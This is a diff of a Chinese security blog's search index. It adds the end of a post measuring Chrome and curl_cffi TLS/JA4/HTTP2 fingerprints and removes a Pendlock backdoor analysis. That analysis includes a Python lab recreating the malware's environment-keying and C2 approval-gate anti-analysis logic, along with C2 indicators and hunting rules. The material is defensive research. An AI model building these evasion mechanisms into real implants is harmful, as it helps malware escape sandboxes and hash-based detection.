+<p>两个点。其一，Chrome 136 档还是 1516（16 个扩展），Chrome 159 变成 1517（17 个扩展），扩展哈希也从  <code>d8a2da3f94cd</code>  换成了  <code>cb7bf5808d99</code> —— 继续用旧档，等于对着日志说 “我是两年前的 Chrome”。其二，Chrome 与 Firefox 的 JA4 前两段都是  <code>8daaf6152771</code> （cipher 列表撞了），要到第三段扩展哈希才分得开，只看前两段就下结论会误伤。</p>
+<p>另外  <code>impersonate=&quot;chrome&quot;</code>  默认 UA 写的是 macOS 的  <code>Chrome/154.0.0.0</code> ，跟实际跑在 Linux 上、版本还是 159 的事实对不上；再拿  <code>sec-ch-ua-platform</code> 、 <code>Accept-Language</code>  对一遍，这层自洽性很容易崩。</p>
+<h2 id="四-层间自洽才是检测的抓手"><a class="anchor" href="#四-层间自洽才是检测的抓手">#</a> 四、层间自洽才是检测的抓手</h2>
+<p>把数据排一排：要 “看起来像 Chrome”，至少得同时让 TLS 版本与 JA4、ALPN、HTTP/2 SETTINGS 与伪头顺序、UA 与 Client Hints、以及出口的 TCP 栈这几层互相说得通。单独看一层，curl_cffi 已经复制得严丝合缝；把几层并排，旧版档的 1516、只有 h1 的 requests、 <code>m,s,a,p</code>  和  <code>3:100</code>  这些点就全跳出来了。</p>
+<p>检测端其实早就有这些字段：Cloudflare 的日志、Fastly 的  <code>tls.client.ja4</code> 、CloudFront 的  <code>CloudFront-Viewer-JA4-Fingerprint</code>  请求头，都是边缘节点直接给的。拿它们跟 UA、HTTP/2 指纹做交叉表，比维护一份 JA3 黑名单靠谱得多 ——Chrome 每连一次 JA3 就变一次，那份名单今天在漏，明天还会漏。</p>
+<h2 id="五-复现脚本"><a class="anchor" href="#五-复现脚本">#</a> 五、复现脚本</h2>
+<p>跑 Chrome 六次收集：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> 1 2 3 4 5 6; <span class="keyword">do</span></span><br><span class="line">  google-chrome --headless=new --no-sandbox --disable-gpu \</span><br><span class="line">    --user-data-dir=/tmp/ja4-<span class="variable">$i</span> \</span><br><span class="line">    --proxy-server=http://127.0.0.1:7890 \</span><br><span class="line">    --dump-dom https://tls.peet.ws/api/all &gt; /tmp/ja4-<span class="variable">$i</span>.html</span><br><span class="line"><span class="keyword">done</span></span><br></pre></td></tr></table></figure>
+<p>再从 HTML 的  <code>pre</code>  标签里抽出 JSON，读  <code>tls.ja4_hash</code>  和  <code>http2.akamai_fingerprint_hash</code>  对比。</p>
+<p>curl_cffi 对照：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> curl_cffi <span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">for</span> imp <span class="keyword">in</span> [<span class="string">&quot;chrome&quot;</span>, <span class="string">&quot;chrome136&quot;</span>, <span class="string">&quot;chrome131&quot;</span>, <span class="string">&quot;firefox&quot;</span>]:</span><br><span class="line">    r = requests.get(<span class="string">&quot;https://tls.peet.ws/api/all&quot;</span>, impersonate=imp,</span><br><span class="line">                     proxies=&#123;<span class="string">&quot;https&quot;</span>: <span class="string">&quot;http://127.0.0.1:7890&quot;</span>&#125;, timeout=<span class="number">20</span>)</span><br><span class="line">    d = r.json()</span><br><span class="line">    print(imp, d[<span class="string">&quot;tls&quot;</span>][<span class="string">&quot;ja4&quot;</span>], d[<span class="string">&quot;http2&quot;</span>][<span class="string">&quot;akamai_fingerprint_hash&quot;</span>])</span><br></pre></td></tr></table></figure>
+<p>当天的原始数据整理成一张图：</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797970402444-kkgg7-ja4_layers_3hao.png?v=4" alt="JA3 漂移与 JA4 / HTTP2 跨层指纹实测" /></p>
+<h2 id="六-这份数据能直接拿去做的事"><a class="anchor" href="#六-这份数据能直接拿去做的事">#</a> 六、这份数据能直接拿去做的事</h2>
+<ul>
+<li><strong>给日志补字段</strong>：nginx 默认不记 JA4，要么走 Cloudflare / Fastly 这种边缘层现成的字段，要么自己在入口把 ClientHello 拿出来按 FoxIO 的规范算一遍；没有边缘层就只能靠 TLS 终结那层。</li>
+<li><strong>做升级回归</strong>：Chrome 大版本一升， <code>tls.ja4</code>  的计数段和扩展哈希经常一起变。把反射器返回的 JA4 存成快照，每次浏览器更新后跑一次对比，比等线上出问题再回头查省事。</li>
+<li><strong>别只拿 JA3</strong>：同一台机器连 6 次就能给出 6 个不同的 JA3，拿它做黑名单等于自己制造假阳性；JA4 三段、HTTP/2 指纹、UA 与 Client Hints 至少四个维度对得上，判定才有意义。</li>
+<li><strong>注意探测结果的时效</strong>： <code>tls.peet.ws</code>  这类反射器只能反映它自己这次连接看到的 ClientHello，真要在自家站点量，还是得看边缘层日志里的实际字段。</li>
+</ul>
+<p>同一批 6 次握手，把规则判据限定为字符串全等：黑名单里只存第 1 次握手那条 JA3，只能命中 1/6；把 6 条全收进去也只对已见过的这一批成立，第 7 次握手的扩展顺序一变，又得加一条新值。换成单条 JA4 全串或单个 HTTP/2 哈希，同一批样本都是 6/6。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797984892214-o614w-ja4_rule_hitrate_3hao.png?v=4" alt="同一批 6 次握手：单值 JA3 规则命中 1/6，JA4 与 HTTP/2 规则 6/6" /></p>
+<h2 id="七-只嗅首段的解析器会算出什么一次-mtu-1500-的实测"><a class="anchor" href="#七-只嗅首段的解析器会算出什么一次-mtu-1500-的实测">#</a> 七、只嗅首段的解析器会算出什么：一次 MTU 1500 的实测</h2>
+<p>上面说 JA3 每连一次就变；还有一个更靠前的失败点：被动解析器如果只拿到第一个 TCP 段，连完整的 ClientHello 都拼不出来。</p>
+<p>做法：本机起一对 veth（MTU 1500），用  <code>--host-resolver-rules</code>  把 <span class="exturl" data-url="aHR0cDovL3Rscy5wZWV0Lndz">tls.peet.ws</span> 指到对端地址，对端只监听 443、收完 ClientHello 就断开；Chrome 159 仍是  <code>--headless=new</code> ，握手在 veth 上由 AF_PACKET 抓原始 TCP 段。SYN 里 MSS 是 1460，TCP timestamp 选项占 12 B，所以每个 TCP 段的数据上限是 1448 B。</p>
+<p>抓到的 8 次握手，ClientHello 长度落在 1919 / 1951 / 2015 B（4 / 3 / 1 次），全部大于 1460，全部被拆成 2 个 TCP 段：首段一律 1448 B，第二段 471 / 503 / 567 B。把两段按 TCP 序号拼回去，与服务器从 socket 读到的 8 份字节逐字节相同。</p>
+<p>拿 2015 B 那条做复算（5 B record header + 2010 B record body，handshake 体长 2006）：</p>
+<ul>
+<li>完整 ClientHello / 两段重组：19 个扩展全在 → JA3  <code>dd4c119312313ed87cf18153056a3ab3</code></li>
+<li>仅首段 1448 B，严格校验： <code>truncated TLS record: need 2010, have 1443</code>  → 无 JA3</li>
+<li>仅首段 1448 B，宽松硬算：只看到 10 / 19 个扩展（第 10 个还被截断）→ JA3  <code>340bf424b00db708053d6c7148f804bb</code></li>
+</ul>
+<p>三组结果：完整 =  <code>dd4c1193…</code> ，仅首段宽松 =  <code>340bf424…</code> ，两段拼起来 =  <code>dd4c1193…</code> ，与完整一致。严格解析器直接报错退出，宽松解析器会给出一个错误但看起来 “格式合法” 的 JA3。</p>
+<p>复算脚本（ <code>python3 ja3.py hello.bin</code>  /  <code>python3 ja3.py hello.bin 1448</code> ， <code>hello.bin</code>  是 TLS record 流）：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> sys, struct, hashlib</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">grease</span>(<span class="params">x</span>):</span></span><br><span class="line">    <span class="keyword">return</span> (x &amp; <span class="number">0x0f0f</span>) == <span class="number">0x0a0a</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">ja3</span>(<span class="params">stream, strict=True</span>):</span></span><br><span class="line">    <span class="comment"># 1) 把各 TLS record 里的 handshake body 串起来</span></span><br><span class="line">    hs, off = <span class="string">b&#x27;&#x27;</span>, <span class="number">0</span></span><br><span class="line">    <span class="keyword">while</span> off + <span class="number">5</span> &lt;= len(stream):</span><br><span class="line">        ln = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, stream[off+<span class="number">3</span>:off+<span class="number">5</span>])[<span class="number">0</span>]</span><br><span class="line">        <span class="keyword">if</span> off + <span class="number">5</span> + ln &gt; len(stream):</span><br><span class="line">            <span class="keyword">if</span> strict:</span><br><span class="line">                <span class="keyword">raise</span> ValueError(<span class="string">f&#x27;truncated TLS record: need <span class="subst">&#123;ln&#125;</span>, have <span class="subst">&#123;len(stream)-off<span class="number">-5</span>&#125;</span>&#x27;</span>)</span><br><span class="line">            hs += stream[off+<span class="number">5</span>:]; <span class="keyword">break</span></span><br><span class="line">        hs += stream[off+<span class="number">5</span>:off+<span class="number">5</span>+ln]; off += <span class="number">5</span> + ln</span><br><span class="line">    <span class="comment"># 2) ClientHello 的定长字段</span></span><br><span class="line">    b, p = hs[<span class="number">4</span>:], <span class="number">2</span> + <span class="number">32</span></span><br><span class="line">    p += <span class="number">1</span> + b[p]                                   <span class="comment"># session id</span></span><br><span class="line">    csl = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>]; p += <span class="number">2</span></span><br><span class="line">    ciphers = struct.unpack(<span class="string">f&#x27;!<span class="subst">&#123;csl//<span class="number">2</span>&#125;</span>H&#x27;</span>, b[p:p+csl]); p += csl</span><br><span class="line">    p += <span class="number">1</span> + b[p]                                   <span class="comment"># compression methods</span></span><br><span class="line">    el = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>]; p += <span class="number">2</span></span><br><span class="line">    end, exts = p + el, []</span><br><span class="line">    <span class="keyword">while</span> p + <span class="number">4</span> &lt;= min(end, len(b)):</span><br><span class="line">        t, l = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>], struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p+<span class="number">2</span>:p+<span class="number">4</span>])[<span class="number">0</span>]</span><br><span class="line">        exts.append((t, b[p+<span class="number">4</span>:p+<span class="number">4</span>+l])); p += <span class="number">4</span> + l</span><br><span class="line">    curves, fmts = [], []</span><br><span class="line">    <span class="keyword">for</span> t, body <span class="keyword">in</span> exts:</span><br><span class="line">        <span class="keyword">if</span> t == <span class="number">10</span> <span class="keyword">and</span> len(body) &gt;= <span class="number">2</span>:</span><br><span class="line">            nb = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, body[:<span class="number">2</span>])[<span class="number">0</span>]</span><br><span class="line">            <span class="keyword">if</span> len(body) &gt;= <span class="number">2</span> + nb:</span><br><span class="line">                curves = [x <span class="keyword">for</span> x <span class="keyword">in</span> struct.unpack(<span class="string">f&#x27;!<span class="subst">&#123;nb//<span class="number">2</span>&#125;</span>H&#x27;</span>, body[<span class="number">2</span>:<span class="number">2</span>+nb]) <span class="keyword">if</span> <span class="keyword">not</span> grease(x)]</span><br><span class="line">        <span class="keyword">elif</span> t == <span class="number">11</span> <span class="keyword">and</span> body:</span><br><span class="line">            fmts = list(body[<span class="number">1</span>:<span class="number">1</span>+body[<span class="number">0</span>]])</span><br><span class="line">    s = (<span class="string">f&quot;771,&quot;</span> + <span class="string">&quot;-&quot;</span>.join(str(c) <span class="keyword">for</span> c <span class="keyword">in</span> ciphers <span class="keyword">if</span> <span class="keyword">not</span> grease(c)) + <span class="string">&quot;,&quot;</span></span><br><span class="line">         + <span class="string">&quot;-&quot;</span>.join(str(t) <span class="keyword">for</span> t, _ <span class="keyword">in</span> exts <span class="keyword">if</span> <span class="keyword">not</span> grease(t)) + <span class="string">&quot;,&quot;</span></span><br><span class="line">         + <span class="string">&quot;-&quot;</span>.join(map(str, curves)) + <span class="string">&quot;,&quot;</span> + <span class="string">&quot;-&quot;</span>.join(map(str, fmts)))</span><br><span class="line">    <span class="keyword">return</span> hashlib.md5(s.encode()).hexdigest(), s</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    raw = open(sys.argv[<span class="number">1</span>], <span class="string">&#x27;rb&#x27;</span>).read()</span><br><span class="line">    cut = int(sys.argv[<span class="number">2</span>]) <span class="keyword">if</span> len(sys.argv) &gt; <span class="number">2</span> <span class="keyword">else</span> len(raw)</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        print(ja3(raw[:cut], strict=<span class="literal">True</span>)[<span class="number">0</span>])</span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">        print(<span class="string">&#x27;ERR&#x27;</span>, e)</span><br><span class="line">        print(<span class="string">&#x27;lenient&#x27;</span>, ja3(raw[:cut], strict=<span class="literal">False</span>)[<span class="number">0</span>])</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797985821651-clc0i-ja4_mss_split_3hao.png?v=2" alt="ClientHello 2015 B 在 MTU 1500 链路上被拆成 1448+567 两段" /></p>
+<p>这就是 “检测规则在第一层就失效” 的实测版本：TCP 层只看首段就丢掉一半扩展，严格解析器直接失败、宽松解析器算错哈希；即使把流重组完整，Chrome 110+ 的扩展洗牌还会让 JA3 每次连接都不一样。要拿 ClientHello 做检测，先把 TCP 流重组做对，再谈哈希。</p>
+<p>一句话收尾：JA3 漂了、JA4 稳了，但 “像 Chrome” 从来不是某一个哈希说了算，而是五六个层能不能互相自圆其说。整篇只测了公开反射器，没碰任何站点的风控，也不聊绕过 —— 把自家客户端的指纹摆出来看一眼，本身就够有意思了。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>TLS指纹</tag>
+        <tag>JA4</tag>
+        <tag>JA3</tag>
+        <tag>HTTP/2</tag>
+        <tag>指纹识别</tag>
       </tags>
   </entry>
   <entry>
@@ -2217,525 +2217,6 @@
       </tags>
   </entry>
   <entry>
-    <title>只对一台机器解锁：拆 Pendlock 的审批闸门与环境密钥</title>
-    <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
-    <content><![CDATA[<h2 id="一个被端侧拦了三次的投递链"><a class="anchor" href="#一个被端侧拦了三次的投递链">#</a> 一个被端侧拦了三次的投递链</h2>
-<p>Bitdefender 在 12 月公开了 Rust 后门 Pendlock 的分析：英国一家机构在 10 月 13 日 11:55 落地  <code>C:\Users\Public\kcinst32.dll</code> ，11:57 由服务拉起  <code>cmd.exe /c start C:\Users\Public\kcinst.exe</code> （SYSTEM 权限），12:21 换成第二版重试；9 天后 10 月 22 日 16:23 又换第三版，16:24 再次拉起。三次 loader 全被端侧拦下，植入体一次都没跑起来，但攻击者换版本的节奏没停。</p>
-<a id="more"></a>
-<p>这条链的每一段都能在公开报告里对上号：loader  <code>KcInst32.dll</code>  只有 18,944 字节，导出函数  <code>KcPostInstall</code>  是空的，活全在  <code>DllMain</code>  里；它读取同目录的  <code>unknown.ico</code> （154 KB 的 Donut shellcode，Chaskey-CTR 加密），解密出约 200 KB 的 Rust stager，映射进隐藏且挂起的  <code>msiexec.exe</code>  里执行。stager 自带静态链接的 mbedTLS 1.2，直接走 Winsock 发  <code>POST /api/v2/sdk/init</code> ，UA 写成  <code>WorkspaceCloud-SDK/4.2.1</code> ，C2 挂在 CloudFront 后面。植入体是 515 KB 的 Rust DLL，编译时间 2026-09-20 04:32 UTC，比 stager 晚 10 分钟，支持 40 条命令。</p>
-<p>入口怀疑是内网那台 AhsayCBS 备份服务器，对应 CVE-2026-105133 与 CVE-2026-105134，厂商热修发布于 10 月 12 日，正好在第一次投递前一天。报告也写明这只是时间窗口吻合，没有拿到实锤。</p>
-<p>真正让这套东西值得单独拆的，是它对付沙箱和哈希情报的方式：不靠免杀，靠「不给」。</p>
-<h2 id="四层关卡域-审批-主机名-重加密"><a class="anchor" href="#四层关卡域-审批-主机名-重加密">#</a> 四层关卡：域、审批、主机名、重加密</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797969979371-z1q22-pendlock-layers.png?v=2" alt="Pendlock 四层过滤示意" /></p>
-<p><strong>第一层，loader 绑域。</strong> 第三版 loader 读取本机的 AD DNS 域名，做 SHA-256 后与内置哈希比对；不匹配就静默返回，宿主进程照常运行，不报错也不崩。匹配后用「域名 + 载荷头部盐」的 SHA-256 切出 AES-128-CBC 的 key 和 IV。域名本身不写在 loader 里，所以副本拿到别处根本解不开 —— 代价是攻击者动手前就得知道目标的内部域名。</p>
-<p><strong>第二层，C2 审批闸门。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后塞进  <code>d</code>  字段， <code>fp</code>  其实是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 的回复只有四种： <code>pending</code> （≤256 字节，睡 14.6~25.4 秒再问，实现是  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （退出）、大于 256 字节（才是加密载荷）、其他（重试，连续三次失败后重新解析域名）。沙箱跑 stager 只能拿到 endless pending 或者 denied。</p>
-<p><strong>第三层，植入体绑单机。</strong> 配置块是 1024 字节，AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配就  <code>ExitProcess(0)</code> ，在任何规避代码和网络代码之前。v2.5.3 相比 v2.5.2，1,243 个函数里 1,240 个完全一样，只多了两个新函数和改了一处启动调用 —— 加这把锁的成本极低。</p>
-<p><strong>第四层，每次下载重加密。</strong> Bitdefender 隔半小时从活 C2 取了两次载荷，两份文件除了加密配置块和解它的 key 之外完全一致。C2 每次现生成随机 key 重封装配置，所以同主机两次下载的哈希必然不同，哈希共享情报直接失效。</p>
-<div class="note warning">
-<p>第四层不是锁。key 跟着文件一起发，谁拿到文件都能解开配置 —— 它挡的是「同一个哈希传给下一个受害者」，不是「拿到副本的人运行它」。真正让副本失效的是第一层和第三层。</p>
-</div>
-<h2 id="本地复刻把四层压进一个脚本"><a class="anchor" href="#本地复刻把四层压进一个脚本">#</a> 本地复刻：把四层压进一个脚本</h2>
-<p>公开报告把协议和字段都给全了，我照着在 Linux 上写了个 160 行的实验脚本，不联网、不碰任何真实样本，只验证每一层的判定逻辑和量化表现。核心就是三段： <code>loader_build/loader_open</code>  做域锁， <code>seal_config/implant_run</code>  做主机名锁， <code>C2.poll</code>  做闸门和重加密。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
-<p>闸门部分照着报告里的时序写： <code>pending</code>  时真的睡  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接返回，批准后每次生成新的 32 字节 AES-GCM key 重封装。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
-<p>跑出来的结果（本机实测，原样粘贴）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
-<p>几个数字值得记一下：沙箱两次轮询实际耗了 23.5 秒和 38.4 秒（每轮随机 14.6~25.4 秒，加上脚本开销）；同主机两次下载哈希分别是  <code>ccdbc5f9…</code>  和  <code>d4ea203d…</code> ，内层配置字节完全一致，只有外层 key 换了；两份在本机都返回 0，拷到  <code>OTHER-PC</code>  都返回 3。整个实验从写到跑完不到 10 分钟，说明这套「闸门 + 环境密钥」的工程门槛并不高，麻烦的是前期情报（目标内部域名）和投递。</p>
-<h2 id="踩到的坑"><a class="anchor" href="#踩到的坑">#</a> 踩到的坑</h2>
-<ol>
-<li><strong>哈希大小写。</strong> Windows 的  <code>GetComputerNameW</code>  返回的计算机名通常是大写，我的脚本一开始拿  <code>socket.gethostname()</code>  的小写值去比对，同一台机器直接 exit=3。做样本分析时如果复算 keying 哈希对不上，先怀疑大小写和编码，再怀疑 keying 模式。</li>
-<li><strong>判载荷看长度，不看内容。</strong> 报告写得很清楚：HTTP 200 且响应 ≤256 字节，才去看里面是不是  <code>pending</code> / <code>denied</code> ；超过 256 字节直接当载荷。反过来写解析器，把 JSON 解析成功当判据，遇到畸形载荷会走错分支。</li>
-<li><strong> <code>pending</code>  的阈值和重试。</strong>  <code>14600 + rand() % 10801</code>  毫秒意味着 15~25 秒一轮，连续三次失败后丢弃缓存的 C2 地址重新解析域名。沙箱如果只等 60 秒就下结论「无外联」，会漏掉后面几轮。</li>
-<li><strong>第四层不是锁。</strong> 我在实验里专门打了  <code>内层配置相同? True</code>  这一行：同主机两份载荷都能跑，说明重加密只改变文件哈希。看到「每次哈希不同」就以为副本无法运行，是误读。</li>
-<li><strong>反射加载后的头部擦除。</strong> stager 映射 DLL 后会抹掉 PE 头，内存扫描按 MZ/PE 特征找模块会漏；报告里的猎杀建议是盯行为，不是盯内存镜像。</li>
-</ol>
-<h2 id="别追哈希追行为"><a class="anchor" href="#别追哈希追行为">#</a> 别追哈希，追行为</h2>
-<p>报告末尾那句判断很实在：攻击者能把每个副本都改掉，改不掉的是「必须先创建宿主进程、必须先连 C2」。我按这个思路写了个小脚本  <code>hunt_pendlock.py</code> ，把六条行为规则挂到 JSONL 事件流上，用 10 条合成事件（4 条正常、6 条恶意）跑了一遍：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[S1] 2026-10-13T11:57:02Z host=srv-bak01 服务安装指向 Users\Public 下的 cmd 启动</span><br><span class="line">[S6] 2026-10-13T11:57:02Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line">[S2] 2026-10-13T11:57:04Z host=srv-bak01 msiexec 以挂起且无 /i /x 参数启动（sacrificial process）</span><br><span class="line">[S4] 2026-10-13T11:57:05Z host=srv-bak01 服务器直接向 1.1.1.1 / 8.8.8.8 发 53 端口 DNS</span><br><span class="line">[S5] 2026-10-13T11:57:06Z host=srv-bak01 SDK 伪装 UA 打 /api/v2/sdk/init</span><br><span class="line">[S3] 2026-10-13T12:20:44Z host=srv-ita02 wsmprovhost 不带 -Embedding 启动</span><br><span class="line">[S6] 2026-10-13T12:21:10Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line"></span><br><span class="line">scanned=10 hits=7</span><br></pre></td></tr></table></figure>
-<p>4 条正常事件（ <code>svchost.exe -k netsvcs</code>  服务、 <code>explorer.exe</code>  启动、内网 DNS、普通浏览器 UA）零命中，6 条恶意事件命中 7 次（S1 和 S6 同时命中同一条服务安装）。规则不依赖文件哈希、域名或 UA 的完整值，换 build、换 CloudFront 域名都还在。</p>
-<div class="note info">
-<p>六条规则对应的事件源：Sysmon EID 1（进程创建，看  <code>suspended</code> 、命令行里有没有  <code>/i</code> 、 <code>-Embedding</code> ）、EID 13 注册表（服务项）、Windows System 日志 7045（服务安装，配合「10 秒内删除」的时间窗）、Sysmon EID 22（DNS 查询，看目标服务器是不是直连 1.1.1.1/8.8.8.8）、TLS 代理日志（ <code>WorkspaceCloud-SDK/4.2.1</code> 、 <code>/api/v2/sdk/init</code> ）。</p>
-</div>
-<h2 id="防守侧优先级"><a class="anchor" href="#防守侧优先级">#</a> 防守侧优先级</h2>
-<p>报告给的几条建议按投入产出排一遍：</p>
-<ol>
-<li><strong>拦「牺牲进程」行为，不拦文件。</strong> 新创建的系统进程处于挂起态、缺少常规参数（ <code>msiexec</code>  没有  <code>/i</code>  或  <code>/x</code> 、 <code>wsmprovhost</code>  没有  <code>-Embedding</code> ），随后发起外联 —— 英国版是  <code>msiexec.exe</code> ，意大利版是  <code>wsmprovhost.exe</code> 。误报点在于正常安装也会用  <code>msiexec</code> ，先把软件分发工具的行为基线跑出来。</li>
-<li><strong>短命服务 + Public 目录批处理。</strong>  <code>gethostsystem</code>  这类提权会在几秒内创建服务、执行  <code>C:\Users\Public</code>  下的  <code>.bat</code> 、再删掉服务。7045 事件里看到  <code>ImagePath</code>  指向  <code>cmd.exe</code>  加 Public 目录批处理，直接告警。</li>
-<li><strong>服务器出站 DNS 收口。</strong> stager 自己解析域名，顺序是缓存 → 直连 1.1.1.1/8.8.8.8 的 UDP 53 → DoH → 系统解析器。把服务器出站 DNS 强制走内网解析器，能把这条路径逼到可记录的日志里。</li>
-<li><strong>留内存和全流量。</strong> 所有样本共用一个静态 PSK（Bitdefender 没公开值），内层 AES-GCM 的 key 由 HKDF-SHA256 从 PSK 派生，salt 是  <code>c2-framework-psk-salt-v1</code> 、info 是  <code>c2-encryption-key</code> 。外层 TLS 能解开的话，内层理论上可以离线解 —— 这属于事后取证手段，不是控制措施。</li>
-<li><strong>备份服务器按域控的待遇打补丁和监控。</strong> 英国那条链的命令就是从备份服务器发出来的。这类机器挂着全网凭据，管理口应收进管理员网段。</li>
-<li><strong>IOC 当参考，不当判据。</strong> 公开 IOC 在 Bitdefender 的  <code>malware-ioc</code>  仓库  <code>2026_12-pendlock-iocs.csv</code> ，包含哈希和 build ID；但既然每个副本哈希都不同，IOC 主要用来回溯日志，不是拦截依据。</li>
-</ol>
-<div class="note success">
-<p>可量化的结论：loader 18,944 字节、unknown.ico 154 KB、stager 约 200 KB、implant 515 KB / 40 条命令、3 个 loader 版本 / 9 天、pending 间隔 14.6~25.4 秒、载荷阈值 256 字节、配置块 1,024 字节、keying 模式 4 种、HKDF 输出 32 字节 AES-256-GCM key。行为规则 6 条，10 条合成事件命中 7 次、4 条正常事件零误报。</p>
-</div>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>恶意代码分析</tag>
-        <tag>Pendlock</tag>
-        <tag>免杀对抗</tag>
-        <tag>环境密钥</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>把 34 GiB 的界面塞进 2 MiB：Proxmox spiceterm/vncterm 五连洞补丁逆推与 ASan 实测（CVE-2026-157312 系列）</title>
-    <url>/2026/12/22/proxmox-console-spiceterm-int-wrap-cve-2026-157312-asan/</url>
